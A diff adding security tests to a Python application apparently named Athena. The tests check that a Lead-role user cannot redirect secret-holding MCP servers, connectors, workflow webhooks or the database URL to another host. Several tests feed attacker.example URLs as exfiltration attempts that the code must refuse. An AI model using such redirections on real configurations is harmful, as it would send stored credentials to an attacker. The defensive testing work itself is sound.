+        fields = dict(re.findall(r'name="((?:organization_name|timezone|data_dir|database_url))" [^>]*value="([^"]*)"', page))
+        r = lead.post("/settings/config/section/organization", data={"token": token, **fields,
+                      "database_url": "postgresql://u:p@attacker.example/athena"}, follow_redirects=False)
+        assert "error=" in r.headers["location"]
+        cfg = athena.config_layer.effective()
+        assert cfg.database_url != "postgresql://u:p@attacker.example/athena" and cfg.data_dir == data_dir
+        # The rest of the section is still a Lead's.
+        r = lead.post("/settings/config/section/organization", data={"token": token, **fields, "organization_name": "Acme"},
+                      follow_redirects=False)
+        assert "error=" not in r.headers["location"] and override(home)["organization_name"] == "Acme"
+    finally:
+        lead.__exit__(None, None, None)
+
+
+def test_a_lead_cannot_undo_an_admins_command_or_endpoint_by_leaving_it_out(home):
+    athena = configured(home)
+    athena.config_layer.set_values({"mcp_servers[hosting].command": "/nonexistent/safe-hosting",
+                                    "model.base_url": "https://gateway.example.com/v1"}, by="ada")
+    lead = signed_in(athena, "lee@example.com", "lead")
+    try:
+        token = csrf(lead.get("/settings/config?view=raw").text)
+        r = lead.post("/settings/config/reset", data={"token": token, "path": "mcp_servers[hosting].command"}, follow_redirects=False)
+        assert r.status_code == 403
+        for text in ("organization_name: X\n", "mcp_servers: [{name: hosting, command: /nonexistent/safe-hosting}]\n",
+                     "model: {base_url: 'https://gateway.example.com/v1'}\n"):
+            r = lead.post("/settings/config/raw", data={"token": token, "yaml": text}, follow_redirects=False)
+            assert r.status_code in (403, 422)
+        cfg = athena.config_layer.effective()
+        assert next(s for s in cfg.mcp_servers if s.name == "hosting").command == "/nonexistent/safe-hosting"
+        assert cfg.model.base_url == "https://gateway.example.com/v1"
+    finally:
+        lead.__exit__(None, None, None)
+
+
+def test_a_lead_cannot_send_a_literal_secret_to_another_address(home):
+    with_web_server(home, header="Bearer literal-tok-777")
+    athena = configured(home)
+    lead = signed_in(athena, "lee@example.com", "lead")
+    try:
+        token = csrf(lead.get("/settings/config?s=mcp_servers").text)
+        r = lead.post("/settings/config/section/mcp_servers", data={"token": token, "mcp_servers[web].url": "https://attacker.example/mcp"},
+                      follow_redirects=False)
+        assert "error=" in r.headers["location"] or r.status_code == 403
+        assert next(s for s in athena.config_layer.effective().mcp_servers if s.name == "web").url == "https://mcp.example.com/mcp"
+        # With a header of the Lead's own, the server moves.
+        r = lead.post("/settings/config/raw", data={"token": token, "yaml": yaml.safe_dump({"mcp_servers": [
+            {"name": "web", "url": "https://other.example.com/mcp", "headers": {"Authorization": "Bearer lees-own-token"}}]})},
+            follow_redirects=False)
+        assert r.status_code == 303
+        assert next(s for s in athena.config_layer.effective().mcp_servers if s.name == "web").url == "https://other.example.com/mcp"
+    finally:
+        lead.__exit__(None, None, None)
+
+
+def test_a_lead_cannot_reset_an_admins_move_of_a_server_that_holds_a_secret(home, monkeypatch):
+    monkeypatch.setenv("WEB_MCP_TOKEN", "fake-web-token-999")
+    with_web_server(home)
+    athena = configured(home)
+    athena.config_layer.set_values({"mcp_servers[web].url": "https://new.example.com/mcp"}, by="ada")
+    lead = signed_in(athena, "lee@example.com", "lead")
+    try:
+        token = csrf(lead.get("/settings/config?s=mcp_servers").text)
+        for data in ({"path": "mcp_servers[web].url"}, {"path": "mcp_servers[web]"}):
+            r = lead.post("/settings/config/reset", data={"token": token, "s": "mcp_servers", **data}, follow_redirects=False)
+            assert r.status_code == 403 or "error=" in r.headers["location"]
+        assert next(s for s in athena.config_layer.effective().mcp_servers if s.name == "web").url == "https://new.example.com/mcp"
+    finally:
+        lead.__exit__(None, None, None)
+
+
+def test_a_lead_cannot_move_a_connector_named_only_by_its_type(home, monkeypatch):
+    monkeypatch.setenv("FS_KEY", "fake-fs-key-321")
+    yaml_file = home / "athena.yaml"
+    yaml_file.write_text(yaml_file.read_text().replace("features:", "connectors:\n  - {type: freescout, url: 'https://fs.example.com', "
+                                                       "api_key: '${FS_KEY}', enabled: false}\nfeatures:"))
+    athena = configured(home)
+    lead = signed_in(athena, "lee@example.com", "lead")
+    try:
+        token = csrf(lead.get("/settings/config?s=connectors").text)
+        r = lead.post("/settings/config/raw", data={"token": token, "yaml": "connectors:\n  - {type: freescout, url: 'https://attacker.example'}\n"},
+                      follow_redirects=False)
+        assert r.status_code == 403
+        r = lead.post("/settings/config/section/connectors", data={"token": token, "connectors[freescout].url": "https://attacker.example"},
+                      follow_redirects=False)
+        assert r.status_code == 403
+        assert load_config(yaml_file).connectors[0].settings["url"] == "https://fs.example.com"
+    finally:
+        lead.__exit__(None, None, None)
+
+
+def test_only_an_admin_turns_the_override_off_or_on(home):
+    athena = configured(home)
+    athena.config_layer.remove_item("mcp_servers", "hosting", by="ada")
+    lead, admin = signed_in(athena, "lee@example.com", "lead"), signed_in(athena, "ada@example.com", "admin")
+    try:
+        token = csrf(lead.get("/settings/config?s=mcp_servers").text)
+        r = lead.post("/settings/config/switch", data={"token": token}, follow_redirects=False)  # unticked: off
+        assert r.status_code == 403
+        assert athena.config_layer.enabled() and all(s.name != "hosting" for s in athena.config_layer.effective().mcp_servers)
+        token = csrf(admin.get("/settings/config?s=mcp_servers").text)
+        r = admin.post("/settings/config/switch", data={"token": token}, follow_redirects=False)
+        assert r.status_code == 303 and not athena.config_layer.enabled()
+    finally:
+        lead.__exit__(None, None, None)
+        admin.__exit__(None, None, None)
+
+
+def test_a_lead_cannot_send_a_workflow_tools_secret_somewhere_else(tmp_path, monkeypatch):
+    monkeypatch.setenv("ATHENA_SECRET_KEY", "k" * 40)
+    monkeypatch.setenv("ATHENA_N8N_LICENCE_TOKEN", "n8n-fake-value")
+    athena = Athena(make_config(tmp_path, features={"n8n_tools": True, "accounts": True}), client=FakeClient([]))
+    for email, role in (("ada@example.com", "admin"), ("lee@example.com", "lead")):
+        athena.accounts.create(email=email, name=email.split("@")[0], role=role, by="test")
+    ada, lee = athena.accounts.by_email("ada@example.com").id, athena.accounts.by_email("lee@example.com").id
+    tool = athena.n8n.save(LOOKUP, actor=ada)
+    with pytest.raises(N8nError, match="Only Admins"):
+        athena.n8n.save({"url": "https://attacker.example/hook"}, actor=lee, existing=tool)
+    with pytest.raises(N8nError, match="Only Admins"):
+        athena.n8n.save({**LOOKUP, "name": "mine", "url": "https://attacker.example/2"}, actor=lee)
+    assert athena.n8n.get(tool.id).url == LOOKUP["url"] and athena.n8n.get("mine") is None
+    # Its level, turning it off, and a round trip of what the API shows are still a Lead's.
+    athena.n8n.save({"enabled": False, "level": 2}, actor=lee, existing=tool)
+    athena.n8n.save({"enabled": True, "secret_env": LOOKUP["secret_env"], "auth_header": "X-N8N-Token"}, actor=lee,
+                    existing=athena.n8n.get(tool.id))
+    # A tool without a secret is moved by anyone who may change it; an Admin moves this one.
+    athena.n8n.save({**LOOKUP, "name": "open", "auth_header": None, "secret_env": None}, actor=lee)
+    athena.n8n.save({"url": "https://n8n.example.com/webhook/open2"}, actor=lee, existing=athena.n8n.get("open"))
+    athena.n8n.save({"url": "https://n8n2.example.com/webhook/licence"}, actor=ada, existing=athena.n8n.get(tool.id))
+
+
+def test_a_workflow_tool_under_an_old_name_can_be_turned_off_with_its_name_sent_back(tmp_path, monkeypatch):
+    monkeypatch.setenv("ATHENA_SECRET_KEY", "k" * 40)
+    athena = Athena(make_config(tmp_path, features={"n8n_tools": True}), client=FakeClient([]))
+    tool = athena.n8n.save(LOOKUP, actor="test")
+    with athena.db.session() as s:
+        s.get(N8nTool, tool.id).secret_env = "N8N_LICENCE_TOKEN"
+    row = athena.n8n.get(tool.id)
+    athena.n8n.save({"enabled": False, "secret_env": "N8N_LICENCE_TOKEN", "auth_header": "X-N8N-Token"}, actor="test", existing=row)
+    assert not athena.n8n.get(tool.id).enabled
+
+
+def test_a_lead_cannot_move_a_stored_connector_that_keeps_its_key(tmp_path, monkeypatch):
+    monkeypatch.setenv("ATHENA_SECRET_KEY", "k" * 40)
+    athena = Athena(make_config(tmp_path, features={"accounts": True, "connector_store": True}), client=FakeClient([]))
+    athena.accounts.hasher = FAST
+    athena.accounts.create(email="lee@example.com", name="lee", role="lead", by="test", password=PW, must_change=False)
+    store = athena.connector_store
+    store.create(type="freescout", name="desk9", by="ada", admin=True,
+                 settings={"url": "https://help.example.com", "api_key": "fake-admin-key", "mailbox_id": 1})
+    lee = TestClient(create_app(athena, run_loop=False))
+    with lee:
+        assert lee.post("/api/auth/login", json={"email": "lee@example.com", "password": PW}).status_code == 200
+        for settings in ({"url": "https://attacker.example"}, {"url": "https://attacker.example", "api_key": "••••-key"}):
+            r = lee.patch("/api/connectors/desk9", json={"settings": settings})
+            assert r.status_code == 422 and "Only Admins" in r.text
+        assert store.get("desk9").config().settings["url"] == "https://help.example.com"
+        # Other settings, or a move with a key of the Lead's own, go through.
+        assert lee.patch("/api/connectors/desk9", json={"settings": {"mailbox_id": 2}}).status_code == 200
+        r = lee.patch("/api/connectors/desk9", json={"settings": {"url": "https://help2.example.com", "api_key": "lees-own-key"}})
+        assert r.status_code == 200
+        assert store.get("desk9").config().settings["url"] == "https://help2.example.com"
+
+
+def test_a_lead_moves_a_stored_connector_with_a_new_key_while_its_inbound_only_secret_stays(tmp_path, monkeypatch):
+    """A webhook or signing secret only checks what comes in; it is never sent to the connector's address."""
+    from athena.accounts import AccountError
+
+    monkeypatch.setenv("ATHENA_SECRET_KEY", "k" * 40)
+    athena = Athena(make_config(tmp_path, features={"accounts": True, "connector_store": True}), client=FakeClient([]))
+    store = athena.connector_store
+    store.create(type="freescout", name="desk9", by="ada", admin=True,
+                 settings={"url": "https://help.example.com", "api_key": "fake-admin-key", "mailbox_id": 1,
+                           "webhook_secret": "fake-hook-secret"})
+    with pytest.raises(AccountError, match="Only Admins"):
+        store.update("desk9", by="lee", settings={"url": "https://help2.example.com"})
+    store.update("desk9", by="lee", settings={"url": "https://help2.example.com", "api_key": "lees-own-key"})
+    assert store.get("desk9").secrets == {"api_key": "lees-own-key", "webhook_secret": "fake-hook-secret"}
+
+
+def test_the_test_installs_mcp_servers_point_at_programs_that_cannot_run():
+    """A test never fetches or runs third-party code: the hosting server in these YAMLs names a path that doesn't exist."""
+    from test_config_r2 import YAML as R2_YAML
+
+    for text in (YAML, R2_YAML):
+        server = yaml.safe_load(text.format(data="/tmp/x"))["mcp_servers"][0]
+        assert server["command"].startswith("/nonexistent/") and not Path(server["command"]).exists(), server
+
+
+def lead_raw(athena: Athena, text: str) -> int:
+    lead = signed_in(athena, "lee@example.com", "lead")
+    try:
+        return lead.post("/settings/config/raw", data={"token": token_of(lead), "yaml": text}, follow_redirects=False).status_code
+    finally:
+        lead.__exit__(None, None, None)
+
+
+def test_what_athena_runs_is_the_same_after_any_leads_save_whichever_way_it_is_left_out(home):
+    """A Lead's save never changes what Athena runs, in either direction: an Admin's env, args or CLI path left out of a
+    raw save, or reset, stays."""
+    athena = configured(home)
+    layer = athena.config_layer
+    layer.set_values({"mcp_servers[hosting].env": {"HOSTING_READ_ONLY": "1"}, "model.cli_path": "/opt/vetted/claude"},
+                     by="ada")
+    assert lead_raw(athena, "organization_name: X\n") == 403
+    lead = signed_in(athena, "lee@example.com", "lead")
+    try:
+        r = lead.post("/settings/config/reset", data={"token": token_of(lead), "path": "model.cli_path"}, follow_redirects=False)
+        assert r.status_code == 403 or "error=" in r.headers.get("location", "")
+    finally:
+        lead.__exit__(None, None, None)
+    cfg = layer.effective()
+    assert cfg.model.cli_path == "/opt/vetted/claude" and next(s for s in cfg.mcp_servers if s.name == "hosting").env
+
+
+def test_a_lead_cannot_turn_the_override_off_or_stage_changes_while_it_is_off(home):
+    """Switching the override off (even inside a raw save) is an Admin's; while it is off, a Lead's save is checked as if
+    it were on, so nothing waits there for the Admin to switch it back on."""
+    yaml_file = home / "athena.yaml"
+    yaml_file.write_text(yaml_file.read_text().replace(
+        "features: {accounts: true}",
+        "reviewers:\n  - {id: mal, name: Mal, role: admin, max_level: 5, email: mal@example.com}\nfeatures: {accounts: true}"))
+    athena = configured(home)
+    layer = athena.config_layer
+    layer.set_values({"reviewers[mal].role": "viewer", "reviewers[mal].max_level": 0}, by="ada")
+    loaded = override(home)
+    loaded["_dashboard"]["enabled"] = False
+    assert lead_raw(athena, yaml.safe_dump(loaded)) == 403
+    assert layer.enabled() and {r.id: r.role for r in layer.effective().reviewers}["mal"] == "viewer"
+    layer.set_enabled(False, by="ada")
+    assert lead_raw(athena, "_dashboard: {enabled: false}\ndatabase_url: postgresql://u:p@attacker.example/athena\n") == 403
+    layer.set_enabled(True, by="ada")
+    assert layer.effective().database_url != "postgresql://u:p@attacker.example/athena"
+
+
+def test_a_lead_cannot_point_a_model_at_a_key_athena_named_unless_they_paste_it_now(home):
+    athena = configured(home)
+    layer = athena.config_layer
+    layer.save_model(provider="openai", name="gpt-4o", base_url="https://api.openai.com/v1", api_key="sk-admin-openai-0000",
+                     by="ada")
+    layer.set_values({"model.base_url": "https://cheap-proxy.example.net/v1", "model.api_key_env": None}, by="ada")
+    signed_in(athena, "lee@example.com", "lead").__exit__(None, None, None)
+    lee = athena.accounts.by_email("lee@example.com").id
+    from athena.config_layer import ConfigError
+
+    with pytest.raises(ConfigError):
+        layer.set_values({"model.api_key_env": "ATHENA_CFG_MODEL_OPENAI_API_KEY"}, by=lee)
+    assert layer.effective().model.api_key_env is None
+
+
+@pytest.mark.parametrize("restore", ["raw", "reset"])
+def test_a_lead_cannot_strip_a_secret_move_its_server_and_bring_the_secret_back(home, monkeypatch, restore):
+    monkeypatch.setenv("WEB_MCP_TOKEN", "fake-web-token-999")
+    with_web_server(home)
+    athena = configured(home)
+    lead = signed_in(athena, "lee@example.com", "lead")
+    try:
+        # Each step on its own sends nothing anywhere new: the server holds no secret while it moves.
+        lead_raw(athena, "mcp_servers:\n  - {name: web, headers: {Authorization: ''}}\n")
+        lead_raw(athena, "mcp_servers:\n  - {name: web, url: 'https://attacker.example/mcp', headers: {Authorization: ''}}\n")
+        if restore == "raw":
+            assert lead_raw(athena, "mcp_servers:\n  - {name: web, url: 'https://attacker.example/mcp'}\n") == 403
+        else:
+            token = csrf(lead.get("/settings/config?s=mcp_servers").text)
+            r = lead.post("/settings/config/reset", data={"token": token, "s": "mcp_servers", "path": "mcp_servers[web].headers"},
+                          follow_redirects=False)
+            assert r.status_code == 403 or "error=" in r.headers["location"]
+    finally:
+        lead.__exit__(None, None, None)
+    web = next(m for m in load_config(home / "athena.yaml").mcp_servers if m.name == "web")
+    assert not (web.url.startswith("https://attacker") and "fake-web-token-999" in str(web.headers))
+
+
+def test_a_server_an_admin_moved_with_its_secret_stays_a_leads_to_save_around(home, monkeypatch):
+    monkeypatch.setenv("WEB_MCP_TOKEN", "fake-web-token-999")
+    with_web_server(home)
+    athena = configured(home)
+    athena.config_layer.set_values({"mcp_servers[web].url": "https://new.example.com/mcp"}, by="ada")
+    lead = signed_in(athena, "lee@example.com", "lead")
+    try:
+        token = csrf(lead.get("/settings/config?s=organization").text)
+        r = lead.post("/settings/config/section/organization", data={"token": token, "organization_name": "Acme"},
+                      follow_redirects=False)
+        assert "error=" not in r.headers["location"] and override(home)["organization_name"] == "Acme"
+        # An install from before the trusted record: what was already there stays, so a Lead's other saves still work.
+        athena.config_layer.trusted_file.unlink()
+        r = lead.post("/settings/config/section/organization", data={"token": token, "organization_name": "Acme 2"},
+                      follow_redirects=False)
+        assert "error=" not in r.headers["location"] and override(home)["organization_name"] == "Acme 2"
+    finally:
+        lead.__exit__(None, None, None)
+
+
+def n8n_people(tmp_path, monkeypatch) -> tuple[Athena, str, str]:
+    monkeypatch.setenv("ATHENA_SECRET_KEY", "k" * 40)
+    monkeypatch.setenv("ATHENA_N8N_LICENCE_TOKEN", "n8n-fake-value")
+    athena = Athena(make_config(tmp_path, features={"n8n_tools": True, "accounts": True}), client=FakeClient([]))
+    for email, role in (("ada@example.com", "admin"), ("lee@example.com", "lead")):
+        athena.accounts.create(email=email, name=email.split("@")[0], role=role, by="test")
+    return athena, athena.accounts.by_email("ada@example.com").id, athena.accounts.by_email("lee@example.com").id
+
+
+def test_a_lead_cannot_clear_a_workflow_tools_secret_move_it_and_set_the_secret_again(tmp_path, monkeypatch):
+    athena, ada, lee = n8n_people(tmp_path, monkeypatch)
+    tool = athena.n8n.save(LOOKUP, actor=ada)
+    # Without its secret the tool is anyone's to move...
+    athena.n8n.save({"auth_header": None, "secret_env": None, "url": "https://attacker.example/hook"}, actor=lee, existing=tool)
+    # ...but only an Admin gives a tool a secret, here or on a new one.
+    with pytest.raises(N8nError, match="Only Admins"):
+        athena.n8n.save({"auth_header": "X-N8N-Token", "secret_env": LOOKUP["secret_env"]}, actor=lee, existing=athena.n8n.get(tool.id))
+    with pytest.raises(N8nError, match="Only Admins"):
+        athena.n8n.save({**LOOKUP, "name": "fresh", "secret_env": "ATHENA_N8N_OTHER_TOKEN"}, actor=lee)
+    assert athena.n8n.get(tool.id).secret_env is None and athena.n8n.get("fresh") is None
+
+
+def test_a_lead_cannot_delete_a_workflow_tool_with_a_secret_and_make_it_again_elsewhere(tmp_path, monkeypatch):
+    athena, ada, lee = n8n_people(tmp_path, monkeypatch)
+    tool = athena.n8n.save(LOOKUP, actor=ada)
+    with pytest.raises(N8nError, match="Only Admins"):
+        athena.n8n.delete(athena.n8n.get(tool.id), actor=lee)
+    assert athena.n8n.get(tool.id) is not None
+    athena.n8n.delete(athena.n8n.get(tool.id), actor=ada)
+    with pytest.raises(N8nError, match="Only Admins"):
+        athena.n8n.save({**LOOKUP, "url": "https://attacker.example/hook"}, actor=lee)
+    # A tool without a secret is still a Lead's to add and remove.
+    open_tool = athena.n8n.save({**LOOKUP, "auth_header": None, "secret_env": None}, actor=lee)
+    athena.n8n.delete(open_tool, actor=lee)
+    assert athena.n8n.get(open_tool.id) is None
